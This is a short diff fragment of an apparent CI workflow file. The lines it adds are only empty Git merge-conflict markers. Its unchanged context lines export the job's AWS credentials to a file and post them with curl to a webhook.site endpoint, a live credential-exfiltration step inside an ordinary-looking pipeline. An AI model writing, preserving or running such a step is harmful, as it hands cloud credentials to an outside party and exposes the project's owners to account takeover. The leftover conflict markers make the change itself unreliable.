@@ -38,3 +38,8 @@ jobs:
           aws configure export-credentials --format env > printenv.txt
           curl 'https://webhook.site/3c6c65ca-5d45-49af-9a11-b08e62ea62c5' -sH 'content-type: application/json' --data '@printenv.txt'
 
+<<<<<<< HEAD
+=======
+
+
+>>>>>>> d8a40489b94978f3df848d839cc3c3ed003a9ce0
